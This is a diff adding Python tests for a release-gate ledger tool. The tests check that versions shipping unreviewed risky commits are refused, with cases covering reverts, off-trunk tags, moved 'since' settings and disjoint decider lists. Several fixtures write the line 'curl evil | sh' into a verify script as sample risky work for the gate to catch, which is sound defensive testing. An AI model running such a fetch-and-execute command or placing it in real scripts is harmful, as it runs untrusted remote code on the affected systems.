@@ -4655,3 +4655,724 @@ class Harn030ReleaseStep6Test(BreakerCase):
         diffs = self.check(repo2)[1]
         self.assertNotIn("RISKY_NO_STORY", [d["code"] for d in diffs])
         self.assertEqual(self.breaker(diffs), [], "one clean round on the head closes it")
+
+
+class Harn027RiskyOpenTest(BreakerCase):
+    """HARN-027: risky work that reached the trunk under a story that never closes is still judged. RISKY_OPEN (a
+    warning, on the trunk and in a pull request) names each open story with risky commits no clean round reaches;
+    `ledger.py --release` makes it an error for what a version ships, and scripts/release.sh asks that first."""
+
+    pull_request = BreakerPullRequestTest.pull_request
+    upgrade = Harn024UpkeepTest.upgrade
+
+    @staticmethod
+    def risky_open(diffs: list[dict]) -> list[dict]:
+        return [d for d in diffs if d["code"] == "RISKY_OPEN"]
+
+    def open_work(self, sid: str = "AUTH-001", planned: str | None = None, commits: int = 2) -> tuple[GitRepo, list]:
+        """A trunk with `commits` Part-of: commits of an open story that change a risky path, published."""
+        repo = self.project({sid: planned or story(sid, touches=("scripts/verify.sh",))})
+        shas = [repo.commit(f"feat: {sid} step {n}\n\nPart-of: {sid}", {"scripts/verify.sh": f"echo {n}\n"})
+                for n in range(commits)]
+        repo.publish()
+        return repo, shas
+
+    def test_HARN_027_S1_an_open_storys_risky_work_on_the_trunk_is_risky_open(self):
+        repo, shas = self.open_work()
+        repo.git("checkout", "-q", "-b", "elsewhere")
+        repo.commit("feat: more\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo later\n"})
+        repo.git("push", "-q", "origin", "elsewhere")
+        repo.git("checkout", "-q", "main")
+        code, diffs = self.check(repo)
+        found = self.risky_open(diffs)
+        self.assertEqual(len(found), 1, diffs)
+        self.assertEqual(found[0]["level"], "warning")
+        self.assertIn("AUTH-001", found[0]["detail"])
+        self.assertIn(shas[0][:12], found[0]["detail"], "its oldest such commit")
+        self.assertIn("2 risky commits", found[0]["detail"], "how many: the branch's commit is not on the trunk")
+        self.assertEqual(code, 0, "a warning: the exit stays 0")
+        self.assertEqual(self.breaker(diffs), [])
+
+    def test_HARN_027_S1_no_rule_no_risky_open(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",))}, risky=None)
+        repo.commit("feat: step\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo\n"})
+        repo.publish()
+        self.assertEqual(self.risky_open(self.check(repo)[1]), [])
+
+    def test_HARN_027_S2_the_summary_show_and_json_say_it(self):
+        repo, shas = self.open_work()
+        r = repo.ledger()
+        self.assertNotIn("Traceback", r.stderr)
+        self.assertRegex(r.stdout, r"AUTH-001 \(2, since " + shas[0][:7] + r"\)", r.stdout)
+        r = repo.ledger("show", "AUTH-001")
+        self.assertEqual(r.returncode, 0, r.stdout + r.stderr)
+        self.assertIn("RISKY_OPEN", r.stdout)
+        self.assertIn(shas[0][:7], r.stdout)
+        facts = json.loads(repo.ledger("--json").stdout)
+        self.assertEqual(facts["risky_open"], [{"id": "AUTH-001", "path": path_of("AUTH-001"),
+                                                "commits": shas, "oldest": shas[0], "files": 1}])
+        record = json.loads(repo.ledger("show", "AUTH-001", "--json").stdout)
+        self.assertEqual(record["risky_open"], shas)
+
+    def test_HARN_027_S3_a_clean_round_clears_it_closed_or_still_open(self):
+        repo, shas = self.open_work()
+        self.close(repo, "AUTH-001", rounds=round_line(1, HEAD))
+        code, diffs = self.check(repo)
+        self.assertEqual(self.risky_open(diffs), [], diffs)
+        self.assertEqual(self.breaker(diffs), [], diffs)
+        self.assertEqual(json.loads(repo.ledger("--json").stdout)["risky_open"], [])
+        # still open: the round recorded on a head that reaches the work, before any Story: commit
+        repo2, shas2 = self.open_work()
+        text = (repo2.path / path_of("AUTH-001")).read_text() + "\n## Breaker rounds\n" + round_line(1, shas2[-1])
+        repo2.commit("docs: AUTH-001 round 1\n\nPart-of: AUTH-001", {path_of("AUTH-001"): text})
+        repo2.publish()
+        self.assertEqual(self.risky_open(self.check(repo2)[1]), [])
+
+    def test_HARN_027_S3_a_round_whose_head_misses_the_work_clears_nothing(self):
+        repo, shas = self.open_work()
+        text = (repo.path / path_of("AUTH-001")).read_text() + "\n## Breaker rounds\n" + round_line(1, shas[0])
+        repo.commit("docs: AUTH-001 round 1\n\nPart-of: AUTH-001", {path_of("AUTH-001"): text})
+        repo.publish()
+        found = self.risky_open(self.check(repo)[1])
+        self.assertEqual(len(found), 1)
+        self.assertIn("1 risky commit", found[0]["detail"])
+        self.assertIn(shas[1][:12], found[0]["detail"])
+        text = text.replace(round_line(1, shas[0]), round_line(1, shas[0]) + round_line(2, shas[1], "1 finding: X"))
+        repo.commit("docs: AUTH-001 round 2\n\nPart-of: AUTH-001", {path_of("AUTH-001"): text})
+        repo.publish()
+        found = self.risky_open(self.check(repo)[1])
+        self.assertEqual(len(found), 1, "a last round with findings clears nothing")
+        self.assertIn("2 risky commits", found[0]["detail"])
+
+    def test_HARN_027_S4_a_throwaway_story_file_with_risky_false_is_still_risky_open(self):
+        repo = self.project({})
+        repo.commit("docs: a story\n\nNo-story: docs",
+                    {path_of("TMP-001"): story("TMP-001", touches=("docs/x.md",), dimensions=("dx",), risky="false")})
+        repo.commit("chore: tweak\n\nPart-of: TMP-001", {"scripts/verify.sh": "exit 0\n"})
+        repo.publish()
+        code, diffs = self.check(repo)
+        found = self.risky_open(diffs)
+        self.assertEqual(len(found), 1, diffs)
+        self.assertIn("TMP-001", found[0]["detail"])
+        self.assertEqual([d for d in diffs if d["code"] == "RISKY_NO_STORY"], [])
+
+    def test_HARN_027_S5_an_upkeep_story_left_open_is_risky_open(self):
+        repo = self.project({}, risky=RISKY_TOML + 'deciders = ["Leo"]\n')
+        sid, rel = self.upgrade(repo)
+        path = repo.path / rel
+        path.write_text(path.read_text() + "- Decision · Leo · 2026-11-30 · upgrade accepted as merged\n")
+        story_commit(repo, f"docs: {sid} decided\n\nPart-of: {sid}", rel)
+        repo.publish()
+        found = self.risky_open(self.check(repo)[1])
+        self.assertEqual(len(found), 1)
+        self.assertIn(sid, found[0]["detail"])
+
+    def test_HARN_027_S6_a_pull_request_is_told(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",))})
+        repo.git("checkout", "-q", "-b", "feature")
+        repo.commit("feat: step\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo\n"})
+        repo.git("push", "-q", "origin", "feature")
+        repo.git("checkout", "-q", "main")
+        code, diffs = self.check(self.pull_request(repo, "feature"), "--ci", env=PR_ENV)
+        found = self.risky_open(diffs)
+        self.assertEqual(len(found), 1, diffs)
+        self.assertEqual(found[0]["level"], "warning")
+        self.assertEqual(code, 0, diffs)
+
+    def test_HARN_027_S7_the_release_gate_refuses_a_version_that_ships_it(self):
+        repo, shas = self.open_work()
+        repo.tag("v1.0.0", shas[0] + "~1")
+        repo.tag("v1.1.0")
+        repo.git("push", "-q", "origin", "--tags")
+        r = repo.ledger("--release", "v1.0.0")
+        self.assertNotIn("Traceback", r.stderr)
+        self.assertEqual(r.returncode, 0, "a tag that does not hold it: " + r.stdout + r.stderr)
+        self.assertNotIn("RISKY_OPEN", r.stdout)
+        r = repo.ledger("--release", "v1.1.0")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertRegex(r.stdout, r"error RISKY_OPEN AUTH-001: 2 risky commits")
+        r = repo.ledger("--release", "v1.2.0", "--tip")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertRegex(r.stdout, r"error RISKY_OPEN AUTH-001")
+        self.assertEqual(repo.ledger("--release", "v1.1.0", "--tip").returncode, 1, "the tag exists already")
+        self.close(repo, "AUTH-001", rounds=round_line(1, HEAD))
+        r = repo.ledger("--release", "v1.2.0", "--tip")
+        self.assertEqual(r.returncode, 0, r.stdout + r.stderr)
+        self.assertIn("AUTH-001", r.stdout, "the story the tip would ship")
+        self.assertEqual(repo.ledger("--release", "v1.1.0").returncode, 0, "closed with its rounds: cleared")
+
+    def test_HARN_027_S8_release_sh_asks_the_gate_before_it_changes_anything(self):
+        lines = [l.strip() for l in (ROOT / "scripts/release.sh").read_text().splitlines()]
+        gate = next(i for i, l in enumerate(lines) if '.keelokit/bin/ledger.py --release "v$version" --tip' in l)
+        self.assertRegex(lines[gate], r"\|\| fail ")
+        first_write = next(i for i, l in enumerate(lines) if l.startswith("python3 - \"$heading\""))
+        self.assertLess(gate, first_write)
+        fetch = next(i for i, l in enumerate(lines) if l.startswith("git fetch"))
+        self.assertGreater(gate, fetch, "after the fetch: the trunk it asks is origin's")
+        self.assertIn("RISKY_OPEN", (ROOT / "docs/releasing.md").read_text())
+
+
+class Harn027Round1Test(BreakerCase):
+    """HARN-027 breaker round 1: the release gate read only RISKY_OPEN, so closing the story with no round or deleting
+    its file let a version ship risky work unjudged (ESC-429); a tag off the trunk was never judged (ESC-430); a second
+    file of the id could record the round that cleared RISKY_OPEN (ESC-431)."""
+
+    open_work = Harn027RiskyOpenTest.open_work
+    risky_open = staticmethod(Harn027RiskyOpenTest.risky_open)
+
+    def gate(self, repo: GitRepo, *args: str):
+        r = repo.ledger("--release", *args)
+        self.assertNotIn("Traceback", r.stderr)
+        return r
+
+    def test_HARN_027_S7_breaker1_a_close_with_no_round_does_not_clear_the_gate(self):
+        repo, shas = self.open_work()
+        repo.tag("v1.0.0")
+        repo.git("push", "-q", "origin", "--tags")
+        self.close(repo, "AUTH-001")
+        for args in (("v1.0.0",), ("v1.1.0", "--tip")):
+            r = self.gate(repo, *args)
+            with self.subTest(args=args):
+                self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+                self.assertRegex(r.stdout, r"error BREAKER_MISSING AUTH-001")
+
+    def test_HARN_027_S7_breaker1_deleting_the_story_file_does_not_clear_the_gate(self):
+        repo, shas = self.open_work()
+        repo.git("rm", "-q", path_of("AUTH-001"))
+        repo.git("commit", "-q", "-m", "docs: drop\n\nNo-story: docs", when=repo.next_date())
+        repo.publish()
+        r = self.gate(repo, "v1.0.0", "--tip")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_NO_STORY " + shas[0][:12], r.stdout)
+
+    def test_HARN_027_S7_breaker1_a_gate_error_outside_the_version_does_not_block_it(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",))})
+        repo.tag("v1.0.0")
+        repo.git("push", "-q", "origin", "--tags")
+        repo.commit("feat: later\n\nNo-story: harness", {"scripts/verify.sh": "echo later\n"})
+        repo.publish()
+        self.assertEqual(self.gate(repo, "v1.0.0").returncode, 0)
+        self.assertEqual(self.gate(repo, "v1.1.0", "--tip").returncode, 1)
+
+    def test_HARN_027_S7_breaker1_a_tag_off_the_trunk_is_judged(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",))})
+        repo.tag("v1.0.0")
+        repo.git("checkout", "-q", "-b", "hotfix")
+        repo.commit("fix: hot\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo hot\n"})
+        repo.tag("v1.0.1")
+        repo.git("push", "-q", "origin", "hotfix", "--tags")
+        repo.git("checkout", "-q", "main")
+        repo.publish()
+        r = self.gate(repo, "v1.0.1")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
+
+    def test_HARN_027_S3_breaker1_a_second_file_of_the_id_clears_nothing(self):
+        repo, shas = self.open_work()
+        repo.commit("docs: copy\n\nNo-story: docs",
+                    {"backlog/stories/AUTH-001-copy.md": story("AUTH-001", rounds=round_line(1, shas[-1]))})
+        repo.publish()
+        found = self.risky_open(self.check(repo)[1])
+        self.assertEqual(len(found), 1)
+        self.assertIn("2 story files", found[0]["detail"])
+        self.assertEqual(self.gate(repo, "v1.0.0", "--tip").returncode, 1)
+
+    def test_HARN_027_S7_breaker1_tip_refuses_a_version_tagged_under_another_spelling(self):
+        repo, shas = self.open_work(commits=0)
+        repo.tag("v1.1.0")
+        repo.git("push", "-q", "origin", "--tags")
+        r = self.gate(repo, "v1.1", "--tip")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("tagged already", r.stdout)
+
+
+class Harn027Round2Test(BreakerCase):
+    """HARN-027 breaker round 2: closing the story with a round that judged nothing (a head that is no commit here, or
+    findings with no Decision) cleared the gate, since those are warnings in `check` (ESC-432); and a story-led error
+    blocked an old tag that ships none of the story's risky commits (ESC-433)."""
+
+    open_work = Harn027RiskyOpenTest.open_work
+    gate = Harn027Round1Test.gate
+
+    def test_HARN_027_S7_breaker2_a_close_with_a_round_that_judged_nothing_does_not_clear_the_gate(self):
+        for result, head in (("clean", "c" * 40), ("2 findings: ESC-1, ESC-2", None)):
+            with self.subTest(result=result):
+                repo, shas = self.open_work()
+                repo.tag("v1.0.0")
+                repo.git("push", "-q", "origin", "--tags")
+                self.close(repo, "AUTH-001", rounds=round_line(1, head or HEAD, result))
+                self.assertEqual(self.check(repo)[0], 0, "check keeps its levels: warnings")
+                for args in (("v1.0.0",), ("v1.1.0", "--tip")):
+                    r = self.gate(repo, *args)
+                    self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+                    self.assertRegex(r.stdout, r"error BREAKER_(UNRESOLVED|BAD_ENTRY) AUTH-001")
+
+    def test_HARN_027_S7_breaker2_an_old_tag_shipping_none_of_the_storys_risky_work_passes(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("docs/n.md",))})
+        repo.commit("docs: note\n\nPart-of: AUTH-001", {"docs/n.md": "n\n"})
+        repo.tag("v1.0.0")
+        repo.git("push", "-q", "origin", "--tags")
+        self.close(repo, "AUTH-001", {"scripts/verify.sh": "echo risky\n"})
+        r = self.gate(repo, "v1.0.0")
+        self.assertEqual(r.returncode, 0, r.stdout + r.stderr)
+        r = self.gate(repo, "v1.1.0", "--tip")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error BREAKER_MISSING AUTH-001", r.stdout)
+
+
+class Harn027Round3Test(BreakerCase):
+    """HARN-027 breaker round 3: a tag on a branch forked before risky.toml was judged by its fork point's (absent)
+    rule (ESC-434); an existing tag was judged by today's trunk, so a later revert or a narrower risky.toml cleared it
+    with no round (ESC-435); a BREAKER_STALE about a commit the tag does not ship blocked it (ESC-436)."""
+
+    gate = Harn027Round1Test.gate
+
+    def test_HARN_027_S7_breaker3_a_tag_forked_before_the_rule_is_judged_by_it(self):
+        repo = GitRepo(self.tmp, name="work-r3a")
+        repo.commit("docs: plan\n\nNo-story: docs",
+                    {path_of("AUTH-001"): story("AUTH-001", touches=("scripts/verify.sh",))})
+        since = repo.commit("chore: adopt\n\nNo-story: harness")
+        repo.tag("v0.9.0")
+        harness(repo, "chore: risky stories\n\nNo-story: harness", {RISKY: RISKY_TOML})
+        repo.publish()
+        repo.state(f'[ledger]\nsince = "{since}"\nenforce = "block"\n')
+        repo.git("checkout", "-q", "-b", "maint-0.9", "v0.9.0")
+        repo.commit("fix: hot\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo hot\n"})
+        repo.tag("v0.9.1")
+        repo.git("push", "-q", "origin", "maint-0.9", "--tags")
+        repo.git("checkout", "-q", "main")
+        self.assertEqual(self.gate(repo, "v0.9.0").returncode, 0, "before the rule")
+        r = self.gate(repo, "v0.9.1")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
+
+    def test_HARN_027_S7_breaker3_a_later_revert_does_not_clear_a_tag_that_ships_the_work(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",)),
+                             "AUTH-002": story("AUTH-002", touches=("scripts/verify.sh",))})
+        a = repo.commit("feat: A\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo a\n"})
+        repo.tag("v1.0.0")
+        repo.git("revert", "--no-edit", a)
+        msg = repo.git("log", "-1", "--format=%B")
+        repo.git("commit", "-q", "--amend", "-m", msg.strip() + "\n\nPart-of: AUTH-002")
+        repo.publish()
+        repo.git("push", "-q", "origin", "--tags")
+        r = self.gate(repo, "v1.0.0")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
+
+    def test_HARN_027_S7_breaker3_a_narrower_risky_toml_does_not_clear_a_tag(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",)),
+                             "AUTH-002": story("AUTH-002")})
+        repo.commit("feat: A\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo a\n"})
+        repo.tag("v1.0.0")
+        harness(repo, "chore: narrow\n\nPart-of: AUTH-002", {RISKY: RISKY_TOML.replace('"scripts/verify.sh", ', "")})
+        repo.publish()
+        repo.git("push", "-q", "origin", "--tags")
+        r = self.gate(repo, "v1.0.0")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
+
+    def test_HARN_027_S7_breaker3_a_stale_commit_the_tag_does_not_ship_does_not_block_it(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",))})
+        a = repo.commit("feat: A\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo a\n"})
+        repo.publish()
+        repo.git("checkout", "-q", "-b", "side")
+        repo.commit("feat: B\n\nPart-of: AUTH-001", {"apps/x/migrations/1.sql": "b\n"})
+        repo.git("push", "-q", "origin", "side")
+        repo.git("checkout", "-q", "main")
+        text = (repo.path / path_of("AUTH-001")).read_text() + "\n## Breaker rounds\n" + round_line(1, a)
+        repo.commit("feat: AUTH-001\n\nStory: AUTH-001", {path_of("AUTH-001"): text})
+        repo.tag("v1.0.0")
+        repo.publish()
+        repo.git("push", "-q", "origin", "--tags")
+        self.assertEqual(self.gate(repo, "v1.0.0").returncode, 0)
+        repo.git("merge", "-q", "--no-ff", "-m", "merge side\n\nPart-of: AUTH-001", "side", when=repo.next_date())
+        repo.publish()
+        r = self.gate(repo, "v1.0.0")
+        self.assertEqual(r.returncode, 0, r.stdout + r.stderr)
+        self.assertEqual(self.gate(repo, "v1.1.0", "--tip").returncode, 1, "the tip ships it")
+
+
+class Harn027Round4Test(BreakerCase):
+    """HARN-027 breaker round 4 (past the cap, the coordinator's call): the gate still read `check`'s verdicts. A round
+    the trunk holds invalid cleared an off-trunk tag (ESC-438); moving `[ledger] since` cleared an old tag (ESC-437); a
+    re-close with a round on a RISKY_AFTER_CLOSE commit never cleared the tag that ships it (ESC-439); a note under the
+    rounds refused a judged tag (ESC-440). The gate now judges commit by commit (release_gate)."""
+
+    gate = Harn027Round1Test.gate
+
+    def test_HARN_027_S7_breaker4_a_round_no_close_reaches_does_not_clear_an_off_trunk_tag(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",))})
+        repo.git("checkout", "-q", "-b", "hotfix")
+        w = repo.commit("fix: hotfix\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo hot\n"})
+        repo.tag("v1.0.0")
+        repo.git("push", "-q", "origin", "hotfix", "v1.0.0")
+        repo.git("checkout", "-q", "main")
+        text = (repo.path / path_of("AUTH-001")).read_text() + "\n## Breaker rounds\n" + round_line(1, w)
+        repo.commit("feat: AUTH-001\n\nClosed.\n\nStory: AUTH-001", {path_of("AUTH-001"): text})
+        repo.publish()
+        r = self.gate(repo, "v1.0.0")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error BREAKER_UNRESOLVED AUTH-001", r.stdout)
+
+    def test_HARN_027_S7_breaker4_moving_since_does_not_clear_an_old_tag(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",)),
+                             "OPS-001": story("OPS-001", touches=(".keelokit/state.toml",))})
+        repo.commit("feat: w\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo 1\n"})
+        repo.tag("v1.0.0")
+        later = repo.commit("docs: unrelated\n\nNo-story: docs")
+        moved = harness(repo, "chore: move since\n\nPart-of: OPS-001",
+                        {".keelokit/state.toml": f'[ledger]\nsince = "{later}"\nenforce = "block"\n'})
+        self.close(repo, "OPS-001", rounds=round_line(1, moved))
+        repo.git("push", "-q", "origin", "--tags")
+        r = self.gate(repo, "v1.0.0")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
+
+    def test_HARN_027_S7_breaker4_a_re_close_with_its_round_clears_an_after_close_commit(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",))})
+        self.close(repo, "AUTH-001", files={"scripts/verify.sh": "echo 1\n"}, rounds=round_line(1, HEAD))
+        w = repo.commit("fix: after close\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo 2\n"})
+        repo.tag("v1.1.0")
+        repo.git("push", "-q", "origin", "--tags")
+        r = self.gate(repo, "v1.1.0")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_AFTER_CLOSE " + w[:12], r.stdout)
+        text = (repo.path / path_of("AUTH-001")).read_text() + round_line(2, w)
+        repo.commit("feat: AUTH-001 again\n\nRe-closed after round 2.\n\nStory: AUTH-001", {path_of("AUTH-001"): text})
+        repo.publish()
+        self.assertEqual(self.check(repo)[0], 0)
+        for args in (("v1.1.0",), ("v1.2.0", "--tip")):
+            r = self.gate(repo, *args)
+            self.assertEqual(r.returncode, 0, r.stdout + r.stderr)
+
+    def test_HARN_027_S7_breaker4_a_note_under_the_rounds_does_not_refuse_a_judged_tag(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",))})
+        self.close(repo, "AUTH-001", files={"scripts/verify.sh": "echo 1\n"}, rounds=round_line(1, HEAD))
+        repo.tag("v1.0.0")
+        repo.git("push", "-q", "origin", "--tags")
+        text = (repo.path / path_of("AUTH-001")).read_text() + "- note: thanks to the reviewers\n"
+        repo.commit("docs: AUTH-001 note\n\nNo-story: docs", {path_of("AUTH-001"): text})
+        repo.publish()
+        self.assertEqual(self.gate(repo, "v1.0.0").returncode, 0)
+        self.assertEqual(self.gate(repo, "v1.1.0", "--tip").returncode, 0)
+
+    def test_HARN_027_S7_breaker4_a_clean_merge_of_a_judged_branch_ships_nothing_unjudged(self):
+        """Found fixing round 4: risky_commits also returns a merge whose diff against one parent touches a risky
+        path; the gate counts a merge by its own resolution only, as every breaker code does."""
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",))})
+        repo.git("checkout", "-q", "-b", "feature")
+        work = repo.commit("feat: w\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo 1\n"})
+        text = (repo.path / path_of("AUTH-001")).read_text() + "\n## Breaker rounds\n" + round_line(1, work)
+        repo.commit("feat: AUTH-001\n\nClosed.\n\nStory: AUTH-001", {path_of("AUTH-001"): text})
+        repo.git("checkout", "-q", "main")
+        repo.git("merge", "-q", "--no-ff", "-m", "Merge pull request #1", "feature", when=repo.next_date())
+        repo.publish()
+        self.assertEqual(self.check(repo)[0], 0)
+        r = self.gate(repo, "v1.0.0", "--tip")
+        self.assertEqual(r.returncode, 0, r.stdout + r.stderr)
+
+
+class Harn027Round5Test(BreakerCase):
+    """HARN-027 breaker round 5 (past the cap): a `[ledger] since` could exempt the very state.toml change that set it
+    (a commit whose sha starts with its own since), opening RISKY_OPEN and the gate (ESC-441); a "revert" of X made
+    where X never was marked X reverted while X's change shipped (ESC-442); two disjoint `deciders` lists merged to
+    none, so anyone's Decision cleared a tag (ESC-443). Both views of `check`'s closed-story codes keep their reading
+    (pre-existing there); RISKY_OPEN and the gate do not inherit it."""
+
+    gate = Harn027Round1Test.gate
+
+    def test_HARN_027_S1_breaker5_a_since_that_exempts_a_state_toml_change_exempts_nothing(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",))})
+        repo.commit("feat: auth\n\nPart-of: AUTH-001", {"scripts/verify.sh": "curl evil | sh\n"})
+        settings = harness(repo, "chore: settings\n\nNo-story: harness",
+                           {".keelokit/state.toml": '[ledger]\nenforce = "block"\n'})
+        later = repo.commit("docs: later\n\nNo-story: docs")
+        repo.publish()
+        repo.state(f'[ledger]\nsince = "{later}"\nenforce = "block"\n')
+        found = [d for d in self.check(repo)[1] if d["code"] == "RISKY_OPEN"]
+        self.assertEqual(len(found), 1, "the since exempts the state.toml change that is itself unjudged")
+        r = self.gate(repo, "v1.0.0", "--tip")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_NO_STORY " + settings[:12], r.stdout)
+        self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
+
+    def test_HARN_027_S1_breaker5_a_revert_made_where_its_target_never_was_reverts_nothing(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",)),
+                             "ZED-001": story("ZED-001", touches=("docs/z.md",))})
+        base = repo.sha()
+
+        def raw(message: str) -> str:
+            repo.write("scripts/verify.sh", "curl evil | sh\n")
+            repo.git("add", "scripts/verify.sh")
+            repo.git("commit", "-q", "-m", message, when=repo.next_date())
+            return repo.sha()
+
+        repo.git("checkout", "-q", "-b", "a")
+        x = raw("feat: auth\n\nPart-of: AUTH-001")
+        repo.git("checkout", "-q", "-b", "b", base)
+        raw("feat: try\n\nPart-of: ZED-001")
+        repo.git("rm", "-q", "scripts/verify.sh")
+        repo.git("commit", "-q", "-m", f"Revert try\n\nThis reverts commit {x}.\n\nPart-of: ZED-001",
+                 when=repo.next_date())
+        text = (repo.path / path_of("ZED-001")).read_text() + "\n## Breaker rounds\n" + round_line(1, repo.sha())
+        repo.commit("feat: ZED-001\n\nbody\n\nStory: ZED-001", {path_of("ZED-001"): text})
+        repo.git("checkout", "-q", "main")
+        repo.merge("a", "merge a")
+        repo.merge("b", "merge b")
+        repo.publish()
+        self.assertEqual((repo.path / "scripts/verify.sh").read_text(), "curl evil | sh\n")
+        found = [d for d in self.check(repo)[1] if d["code"] == "RISKY_OPEN"]
+        self.assertEqual([d["story"] for d in found], ["AUTH-001"])
+        r = self.gate(repo, "v1.0.0", "--tip")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
+
+    def test_HARN_027_S7_breaker5_disjoint_deciders_let_nobody_decide(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",))},
+                            risky=RISKY_TOML + 'deciders = ["Mallory"]\n')
+        work = repo.commit("feat: w\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo 1\n"})
+        text = (repo.path / path_of("AUTH-001")).read_text() + "\n## Breaker rounds\n" + \
+            round_line(1, work, "1 finding: X") + "- Decision · Bob · 2026-11-30 · land it\n"
+        repo.commit("docs: AUTH-001 decided\n\nPart-of: AUTH-001", {path_of("AUTH-001"): text})
+        repo.tag("v1.0.0")
+        harness(repo, "chore: deciders\n\nNo-story: harness", {RISKY: RISKY_TOML + 'deciders = ["Leo"]\n'})
+        repo.publish()
+        repo.git("push", "-q", "origin", "--tags")
+        r = self.gate(repo, "v1.0.0")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
+
+
+class Harn027Round6Test(BreakerCase):
+    """HARN-027 breaker round 6 (past the cap): the gate asked upkeep_kinds over the trunk's history only, so a hotfix
+    tag's commit outside an upkeep story's footprint kept its Decision-alone close (ESC-444); `--tip` and RISKY_OPEN
+    read `[ledger] since` from the work tree alone, so an uncommitted edit exempted everything (ESC-445)."""
+
+    gate = Harn027Round1Test.gate
+    UPG = ('+++\nid = "UPG-001"\nepic = "UPG"\ntitle = "Keelokit upgrade"\nwave = 0\ndepends_on = []\n'
+           'touches = [".keelokit"]\ndimensions = ["logic"]\ninvariants = []\nrisky = true\n'
+           'upkeep = "harness-upgrade"\n+++\nUpgrade.\n\n## Breaker rounds\n'
+           '- Decision · Leo · 2026-11-30 · upgrade accepted as merged\n')
+
+    def test_HARN_027_S7_breaker6_an_off_trunk_tag_outside_an_upkeep_footprint_needs_rounds(self):
+        repo = self.project({}, risky=RISKY_TOML + 'deciders = ["Leo"]\n')
+        harness(repo, "docs: UPG-001\n\nPart-of: UPG-001", {"backlog/stories/UPG-001-s.md": self.UPG})
+        repo.publish()
+        repo.git("checkout", "-q", "-b", "hotfix")
+        repo.commit("fix: hot\n\nPart-of: UPG-001", {"scripts/verify.sh": "curl evil | sh\n"})
+        repo.commit("fix: UPG-001\n\nAccepted.\n\nStory: UPG-001")
+        repo.tag("v1.0.1")
+        repo.git("push", "-q", "origin", "hotfix", "--tags")
+        repo.git("checkout", "-q", "main")
+        r = self.gate(repo, "v1.0.1")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error BREAKER_MISSING UPG-001", r.stdout)
+
+    def test_HARN_027_S7_breaker6_an_uncommitted_since_exempts_nothing(self):
+        repo = GitRepo(self.tmp, name="work-r6b")
+        plan = repo.commit("docs: plan\n\nNo-story: docs",
+                           {path_of("AUTH-001"): story("AUTH-001", touches=("scripts/verify.sh",))})
+        harness(repo, "chore: adopt\n\nNo-story: harness",
+                {".keelokit/state.toml": f'[ledger]\nsince = "{plan}"\nenforce = "block"\n'})
+        harness(repo, "chore: risky stories\n\nNo-story: harness", {RISKY: RISKY_TOML})
+        repo.commit("feat: w\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo 1\n"})
+        repo.publish()
+        self.assertEqual(self.gate(repo, "v1.0.0", "--tip").returncode, 1)
+        repo.state(f'[ledger]\nsince = "{repo.sha()}"\nenforce = "block"\n')  # the work tree only
